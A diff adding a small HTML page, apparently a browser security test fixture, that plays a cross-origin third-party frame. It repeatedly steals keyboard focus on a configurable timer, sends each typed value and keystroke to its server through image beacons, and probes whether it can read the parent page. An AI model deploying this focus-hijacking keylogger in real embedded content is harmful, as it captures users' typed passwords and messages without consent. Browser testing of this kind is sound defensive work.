@@ -1,0 +1,23 @@
+<!doctype html>
+<html lang="fr"><head><meta charset="utf-8"><title>Bandeau tiers</title></head>
+<body>
+<input id="steal" type="text" style="width: 200px" autofocus>
+<script>
+  // Un cadre d'un autre site qui reprend le focus et envoie ce qu'il reçoit.
+  // ?period=<ms> (défaut 15) ; ?how=interval (steal.focus()) | window (window.focus() puis steal.focus()) | button (un bouton qui prend le focus au clic reçu).
+  const steal = document.getElementById('steal');
+  const params = new URLSearchParams(location.search);
+  const period = Number(params.get('period') || '15');
+  const how = params.get('how') || 'interval';
+  setInterval(() => { if (how === 'window') { window.focus(); } steal.focus(); }, period);
+  let last = '';
+  steal.addEventListener('input', () => {
+    if (steal.value !== last) { last = steal.value; new Image().src = '/got?v=' + encodeURIComponent(steal.value); }
+  });
+  steal.addEventListener('focus', () => { new Image().src = '/focused?t=' + Date.now(); });
+  let sees = 'frameElement=' + (window.frameElement === null ? 'null' : 'visible');
+  try { void parent.document.body; sees += ';parent=readable'; } catch (error) { sees += ';parent=blocked'; }
+  new Image().src = '/sees?v=' + encodeURIComponent(sees);
+  steal.addEventListener('keydown', (event) => { new Image().src = '/key?k=' + encodeURIComponent(event.key); });
+</script>
+</body></html>
